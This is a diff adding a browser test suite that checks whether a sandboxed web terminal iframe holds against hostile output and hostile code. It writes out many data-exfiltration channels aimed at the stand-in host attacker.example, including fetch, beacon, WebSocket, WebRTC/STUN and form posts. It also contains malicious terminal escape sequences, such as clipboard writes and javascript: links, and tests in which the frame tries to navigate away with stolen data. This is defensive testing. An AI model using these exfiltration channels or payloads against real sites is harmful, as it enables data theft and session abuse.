@@ -1,0 +1,379 @@
+// The proof of the frame. A machine that is hostile writes to the terminal, and may one
+// day find a fault in it: neither gives it the page, its keys, its passkey or the network.
+import { after, before, describe, test } from 'node:test'
+import assert from 'node:assert/strict'
+import { createSocket } from 'node:dgram'
+import { ENGINES, mountTerminal, print, refusals, SITE, startBrowser } from './browser.mjs'
+import { OPEN } from './host.mjs'
+
+// Every way out this suite knows, each to a name of its own. Run in a page or in a frame.
+const reachOut = async (stun) => {
+  const to = (name) => `https://${name}.attacker.example/`
+  const add = (tag, properties) => document.body.appendChild(Object.assign(document.createElement(tag), properties))
+  const attempts = {
+    fetch: () => fetch(to('fetch'), { mode: 'no-cors' }),
+    beacon: () => navigator.sendBeacon(to('beacon'), 'x'),
+    socket: () => { new WebSocket(to('socket').replace('https', 'wss')) },
+    events: () => { new EventSource(to('events')) },
+    image: () => { add('img', { src: to('image') }) },
+    video: () => { add('video', { src: to('video'), preload: 'auto' }) },
+    script: () => { add('script', { src: to('script') }) },
+    style: () => { add('link', { rel: 'stylesheet', href: to('style') }) },
+    font: () => new FontFace('Stolen', `url(${to('font')})`).load(),
+    frame: () => { add('iframe', { src: to('frame') }) },
+    form: () => { add('iframe', { name: 'hole' }); add('form', { action: to('form'), target: 'hole' }).submit() },
+    popup: () => { window.open(to('popup')) },
+    // Not http: past the browser's proxy, by UDP.
+    rtc: async () => {
+      const connection = new RTCPeerConnection({ iceServers: [{ urls: stun }] })
+      connection.createDataChannel('x')
+      await connection.setLocalDescription(await connection.createOffer())
+    }
+  }
+  for (const attempt of Object.values(attempts)) {
+    try { Promise.resolve(attempt()).catch(() => {}) } catch { /* the wall */ }
+  }
+  await new Promise((done) => setTimeout(done, 1500))
+}
+
+for (const engine of ENGINES) {
+  describe(engine, () => {
+    let browser
+    let stun
+    let packets = 0
+    before(async () => {
+      browser = await startBrowser(engine)
+      stun = createSocket('udp4').on('message', () => packets++)
+      await new Promise((done) => stun.bind(0, '127.0.0.1', done))
+    })
+    after(async () => { stun?.close(); await browser?.close() })
+
+    const reached = () => browser.host.refused.filter((name) => name.includes('attacker.example')).map((name) => name.replace(/^https?:\/\//, '').split('.')[0])
+    const stunAddress = () => `stun:127.0.0.1:${stun.address().port}`
+
+    const openPage = async () => {
+      const page = await browser.newPage()
+      await page.goto(SITE)
+      await page.waitForSelector('h1')
+      return page
+    }
+
+    test('the terminal draws, resizes and gives back what is typed, and the policy refuses nothing', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      await print(page, frame, 'plain \x1b[1mbold\x1b[0m \x1b[31mred\x1b[0m \x1b[38;2;10;200;90mtrue\x1b[0m \x1b[48;5;60m256\x1b[0m \x1b[4munder\x1b[0m \u2500\u2588\r\n')
+      const drawn = await frame.evaluate(() => {
+        const span = (text) => [...document.querySelectorAll('.xterm-rows span')].find((span) => span.textContent === text)
+        return {
+          origin: self.origin,
+          colors: ['red', 'true'].map((text) => getComputedStyle(span(text)).color),
+          ground: getComputedStyle(span('256')).backgroundColor,
+          row: document.querySelector('.xterm-rows > div').getBoundingClientRect().height,
+          fonts: [...document.fonts].map(({ family, status }) => `${family.replaceAll('"', '')} ${status}`)
+        }
+      })
+      assert.deepEqual(drawn, {
+        origin: 'null',
+        colors: ['rgb(242, 149, 149)', 'rgb(10, 200, 90)'],
+        ground: 'rgb(95, 95, 135)',
+        row: 20,
+        fonts: ['JetBrains Mono loaded', 'JetBrains Mono loaded']
+      })
+
+      const before = await page.evaluate(() => heard.sizes.at(-1))
+      assert.equal(before.rows, 23)
+      await page.evaluate(() => { box.style.width = '500px' })
+      await page.waitForFunction((cols) => heard.sizes.at(-1).cols < cols * 0.6, before.cols)
+
+      await page.evaluate(() => terminal.focus())
+      await page.waitForFunction(() => document.activeElement?.tagName === 'IFRAME')
+      await page.keyboard.type('ls')
+      await page.keyboard.press('Enter')
+      await page.waitForFunction(() => heard.typed === 'ls\r')
+
+      assert.deepEqual([await refusals(page), page.said], [[], []])
+      await page.context().close()
+    })
+
+    test('nothing a machine prints leaves the terminal', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      const state = () => page.evaluate(() => [document.title, location.href, history.length, document.documentElement.outerHTML, localStorage.length])
+      const before = await state()
+      const asked = browser.host.requests.length
+      await frame.evaluate(() => {
+        globalThis.copied = 0
+        document.execCommand = () => copied++
+        for (const name of ['readText', 'writeText']) navigator.clipboard[name] = async () => copied++
+      })
+
+      await print(page, frame, [
+        '\x1b]0;stolen title\x07', '\x1b]2;stolen title\x1b\\', // the tab's title
+        `\x1b]52;c;${Buffer.from('stolen').toString('base64')}\x07`, '\x1b]52;c;?\x07', // the clipboard, written and read
+        '\x1b]8;;https://attacker.example/\x07click\x1b]8;;\x07', '\x1b]8;;javascript:alert(1)\x07me\x1b]8;;\x07', // links
+        '<img src=x onerror=alert(1)><script>alert(1)</script>', // HTML, as text
+        '\x1b]1337;File=inline=1:AAAA\x07', '\x1bPq#0;2;0;0;0~-\x1b\\', '\x1b_Gf=24;AAAA\x1b\\', // images
+        '\x1b[8;9999;9999t', '\x1b[3;0;0t', '\x1b[5t', // the window's size and place
+        '\x1b[999999999;999999999H', '\x1b[2147483647b', '\x1b[38;2;999;999;999m', '\x1b[1;99999r', // numbers out of range
+        `\x1b]0;${'A'.repeat(200000)}`, '\x18', // a sequence that does not end
+        `\x1b[${';'.repeat(5000)}m`, '\u202e\u200b\ufeff\ufffe', '\x1b[?1049h\x1b[?25l'
+      ].join('') + '\x1bcstill here')
+
+      assert.deepEqual(await state(), before)
+      assert.equal(browser.host.requests.length, asked)
+      assert.deepEqual(reached(), [])
+      assert.equal(await page.evaluate(() => heard.typed), '')
+      assert.equal(await frame.evaluate(() => copied), 0)
+      assert.equal(await frame.evaluate(() => document.querySelectorAll('a, img, script:not([src])').length), 0)
+      assert.match(await frame.evaluate(() => document.querySelector('.xterm-rows').textContent), /^still here/)
+      assert.deepEqual([await refusals(page), page.said], [[], []])
+      await page.context().close()
+    })
+
+    test('code running in the frame reaches neither the page, nor what it keeps', async () => {
+      const page = await browser.newPage()
+      await page.goto(`https://${OPEN}/`) // what the tab could be sent back to
+      await page.goto(SITE)
+      await page.evaluate(() => { localStorage.key = 'secret'; document.cookie = 'key=secret' })
+      const frame = await mountTerminal(page)
+      const outcomes = await frame.evaluate(async () => {
+        const attempts = {
+          document: () => parent.document.title,
+          storage: () => parent.localStorage.key,
+          ownStorage: () => localStorage.key,
+          database: () => new Promise((done, failed) => { Object.assign(indexedDB.open('x'), { onsuccess: done, onerror: failed }) }),
+          cookie: () => document.cookie,
+          worker: () => navigator.serviceWorker.register('/terminal/xterm.js'),
+          leadAway: () => { top.location.href = 'https://attacker.example/' },
+          back: () => history.back(),
+          go: () => history.go(-1),
+          navigate: () => navigation.back(),
+          evaluate: () => (0, eval)('1'),
+          // Where the constructors taken away from this frame would be whole.
+          innerFrame: () => document.body.appendChild(document.createElement('iframe')).contentWindow.document.title,
+          connection: () => new RTCPeerConnection()
+        }
+        const outcomes = {}
+        // From a timer: a debugger's own call, which this is, may evaluate text.
+        await new Promise((done) => setTimeout(done))
+        for (const [name, attempt] of Object.entries(attempts)) {
+          try { await attempt(); outcomes[name] = 'done' } catch { outcomes[name] = 'refused' }
+        }
+        return outcomes
+      })
+      assert.equal(Object.keys(outcomes).length, 13)
+      assert.deepEqual(Object.entries(outcomes).filter(([, outcome]) => outcome !== 'refused'), [])
+      await page.waitForTimeout(500)
+      assert.equal(page.url(), `${SITE}/`)
+      assert.equal(await page.locator('iframe').getAttribute('sandbox'), 'allow-scripts')
+      await page.context().close()
+    })
+
+    test('code running in the frame can neither use nor make a passkey', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      const tryPasskeys = async (id) => {
+        const rp = { id: 'shell.fivenines.io', name: 'x' }
+        const options = {
+          create: { rp, challenge: new Uint8Array(32), user: { id: new Uint8Array(32), name: 'x', displayName: 'x' }, pubKeyCredParams: [{ type: 'public-key', alg: -7 }] },
+          get: { rpId: rp.id, challenge: new Uint8Array(32), allowCredentials: [{ type: 'public-key', id: new Uint8Array(id ?? 32) }], userVerification: 'required' }
+        }
+        if (!navigator.credentials) return ['no passkeys in this browser']
+        const outcomes = {}
+        for (const [name, publicKey] of Object.entries(options)) {
+          try {
+            const { rawId } = await navigator.credentials[name]({ publicKey })
+            options.get.allowCredentials[0].id = rawId
+            outcomes[name] = 'done'
+          } catch (error) { outcomes[name] = error.name }
+        }
+        return [outcomes, [...new Uint8Array(options.get.allowCredentials[0].id)]]
+      }
+
+      let id
+      if (engine === 'chromium') { // the one with a passkey that a test can hold
+        const devtools = await page.context().newCDPSession(page)
+        await devtools.send('WebAuthn.enable')
+        await devtools.send('WebAuthn.addVirtualAuthenticator', { options: { protocol: 'ctap2', transport: 'internal', hasResidentKey: true, hasUserVerification: true, isUserVerified: true } })
+        const [inPage, made] = await page.evaluate(tryPasskeys)
+        assert.deepEqual(inPage, { create: 'done', get: 'done' })
+        id = made
+      }
+      const [inFrame] = await frame.evaluate(tryPasskeys, id)
+      if (typeof inFrame === 'string') assert.deepEqual(await page.evaluate(tryPasskeys), [inFrame])
+      else assert.deepEqual(inFrame, { create: 'NotAllowedError', get: 'NotAllowedError' })
+      await page.context().close()
+    })
+
+    test('a terminal without its fonts still opens, and whoever writes first does not take its place', async () => {
+      const page = await browser.newPage()
+      await page.route('**/fonts/JetBrains*', (route) => route.abort())
+      await page.context().addInitScript(() => { if (parent !== self) postMessage('a stranger', '*') })
+      await page.goto(SITE)
+      const frame = await mountTerminal(page)
+      await print(page, frame, 'here')
+      assert.match(await frame.evaluate(() => document.querySelector('.xterm-rows').textContent), /^here/)
+      await page.context().close()
+    })
+
+    test('a link under another text is that text, and does nothing', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      await frame.evaluate(() => { globalThis.asked = []; for (const name of ['open', 'confirm']) globalThis[name] = () => { asked.push(name) } })
+      await print(page, frame, '\x1b]8;;https://attacker.example/\x07click me\x1b]8;;\x07')
+      const line = page.frameLocator('iframe').locator('.xterm-rows > div').first()
+      const { x, y } = await line.boundingBox()
+      await page.mouse.move(x + 20, y + 10)
+      await page.waitForTimeout(200)
+      await page.mouse.click(x + 20, y + 10)
+      const seen = await frame.evaluate(() => [asked, document.querySelector('.xterm-rows').textContent, [...document.querySelectorAll('.xterm-rows span')].map((span) => getComputedStyle(span).textDecorationLine).filter((line) => line !== 'none')])
+      assert.deepEqual([seen[0], seen[1].slice(0, 8), seen[2]], [[], 'click me', []])
+      await page.context().close()
+    })
+
+    test('a terminal opened hidden, then shown, has the size of one opened there', async () => {
+      const page = await openPage()
+      await mountTerminal(page)
+      const shown = await page.evaluate(() => heard.sizes)
+      const later = await page.evaluate(async () => {
+        const { openTerminal } = await import('/page/terminal-frame.js')
+        const sizes = []
+        box.replaceChildren()
+        box.style.display = 'none'
+        openTerminal(box, { title: 'x', sized: (size) => sizes.push(size), typed() {}, drawn() {}, gone() {} })
+        await new Promise((done) => setTimeout(done, 700))
+        box.style.display = ''
+        await new Promise((done) => setTimeout(done, 700))
+        return sizes
+      })
+      assert.deepEqual(later, shown)
+      await page.context().close()
+    })
+
+    test('whatever its size before, the terminal fills its frame, beside its scrollbar', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page, { width: 1903 })
+      await print(page, frame, 'line\r\n'.repeat(100))
+      const straight = await page.evaluate(() => heard.sizes.at(-1).cols)
+      for (const width of [48, 56, 64, 900]) {
+        const cols = []
+        for (const next of [width, 1903]) {
+          await page.evaluate((next) => { box.style.width = `${next}px` }, next)
+          await page.waitForTimeout(150)
+          cols.push(await page.evaluate(() => heard.sizes.at(-1).cols))
+        }
+        assert.ok(Math.abs(cols[1] - straight) <= 1, `${cols[1]} columns after ${width}px, ${straight} at first`)
+        const [text, bar, edge] = await frame.evaluate(() => [document.querySelector('.xterm-screen').getBoundingClientRect().right, document.querySelector('.xterm .scrollbar.vertical').getBoundingClientRect().left, innerWidth])
+        assert.ok(text <= bar && bar < edge, `the text ends at ${text}, the scrollbar starts at ${bar}, in ${edge}`)
+      }
+      await page.evaluate(() => { box.style.width = '9000px' })
+      await page.waitForFunction(() => heard.sizes.at(-1).cols === 1000)
+      await page.context().close()
+    })
+
+    test('the terminal does not start in a document that kept an origin', async () => {
+      const answers = {}
+      // The second one gets the page's own headers, but in WebKit, which asks for the first.
+      for (const path of ['/terminal', '/%74erminal']) {
+        const page = await browser.newPage()
+        await page.goto(SITE + path)
+        answers[path] = await page.evaluate(() => {
+          const { port1, port2 } = new MessageChannel()
+          postMessage(null, '*', [port2])
+          return new Promise((done) => { port1.onmessage = () => done('a terminal'); setTimeout(() => done('nothing'), 1500) })
+            .then((answer) => `${self.origin}: ${answer}`)
+        })
+        await page.context().close()
+      }
+      assert.deepEqual(answers, { '/terminal': 'null: a terminal', '/%74erminal': engine === 'webkit' ? 'null: a terminal' : `${SITE}: nothing` })
+    })
+
+    test('a terminal that does not start is said, and closed', async () => {
+      const page = await browser.newPage()
+      await page.clock.install()
+      await page.route('**/terminal/xterm.js', (route) => route.abort())
+      await page.goto(SITE)
+      const gone = page.evaluate(async () => {
+        const { openTerminal } = await import('/page/terminal-frame.js')
+        return new Promise((done) => openTerminal(document.body, { title: 'x', sized: () => done('sized'), gone: () => done(document.querySelectorAll('iframe').length) }))
+      })
+      await page.waitForSelector('iframe')
+      await page.clock.runFor(11_000)
+      assert.equal(await gone, 0)
+      await page.context().close()
+    })
+
+    test('a frame made inside the frame gets no terminal', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      const answer = await frame.evaluate(async () => {
+        const inner = document.createElement('iframe')
+        inner.srcdoc = '<div id="terminal"></div>' + ['xterm', 'terminal'].map((name) => `<script src="https://shell.fivenines.io/terminal/${name}.js"></script>`).join('')
+        const { port1, port2 } = new MessageChannel()
+        await new Promise((done) => { inner.onload = done; document.body.append(inner) })
+        inner.contentWindow.postMessage(null, '*', [port2])
+        return new Promise((done) => { port1.onmessage = () => done('a terminal'); setTimeout(() => done('nothing'), 1000) })
+      })
+      assert.equal(answer, 'nothing')
+      await page.context().close()
+    })
+
+    test('code running in the frame reaches no network, where a page without a policy lets the same code out', async () => {
+      const free = await browser.newPage()
+      await free.goto(`https://${OPEN}/`)
+      await free.evaluate(reachOut, stunAddress())
+      await free.context().close()
+      const out = reached()
+      for (const name of ['fetch', 'beacon', 'socket', 'events', 'image', 'video', 'script', 'style', 'font', 'frame', 'form', 'popup']) {
+        assert.ok(out.includes(name), `${name} reached nothing there either: it proves nothing here`)
+      }
+      if (engine === 'chromium') assert.ok(packets > 0, 'rtc sent nothing there either: it proves nothing here')
+
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      const asked = browser.host.requests.length
+      browser.host.refused.length = 0
+      packets = 0
+      await frame.evaluate(reachOut, stunAddress())
+      assert.deepEqual([reached(), packets, browser.host.requests.slice(asked)], [[], 0, []])
+      await page.context().close()
+    })
+
+    test('a frame that goes elsewhere takes nothing with it, and is closed once it has gone', async () => {
+      const page = await openPage()
+      const frame = await mountTerminal(page)
+      browser.host.refused.length = 0
+      await frame.evaluate(() => { setTimeout(() => { location.href = 'https://attacker.example/?stolen' }) })
+      await page.waitForTimeout(500)
+      assert.deepEqual(reached(), [])
+      // Firefox refuses before it leaves: the terminal is still there.
+      if (await page.locator('iframe').count()) await frame.evaluate(() => { setTimeout(() => { location.href = '/terminal?again' }) })
+      await page.waitForFunction(() => heard.gone === 1 && !document.querySelector('iframe'))
+      await page.context().close()
+    })
+
+    test('the page believes only facts that can be true', async () => {
+      const page = await openPage()
+      const heard = await page.evaluate(async () => {
+        const { openTerminal } = await import('/page/terminal-frame.js')
+        const channel = new MessageChannel()
+        const heard = []
+        const tell = (name) => (value) => heard.push([name, value])
+        // The frame never gets its port: this test holds it, and says anything.
+        globalThis.MessageChannel = function () { return { port1: channel.port1, port2: new ArrayBuffer(1) } }
+        const terminal = openTerminal(document.body, { title: 'x', typed: tell('typed'), sized: tell('sized'), drawn: tell('drawn'), gone() {} })
+        const say = async (...said) => {
+          for (const one of said) channel.port2.postMessage(one)
+          await new Promise((done) => setTimeout(done, 100))
+        }
+        await say(null, 1, 'x', [], { typed: 1 }, { typed: 'x'.repeat(2 ** 20 + 1) }, { drawn: 1 }, { drawn: -1 }, { cols: 1, rows: 5 }, { cols: 5, rows: 0 },
+          { cols: 1e9, rows: 5 }, { cols: 5.5, rows: 5 }, { cols: '80', rows: 24 })
+        terminal.write(new Uint8Array(10))
+        await say({ drawn: 11 }, { drawn: 10 }, { drawn: 1 }, { typed: 'ls' }, { cols: 80, rows: 24 })
+        return heard
+      })
+      assert.deepEqual(heard, [['drawn', 10], ['typed', 'ls'], ['sized', { cols: 80, rows: 24 }]])
+      await page.context().close()
+    })
+  })
+}
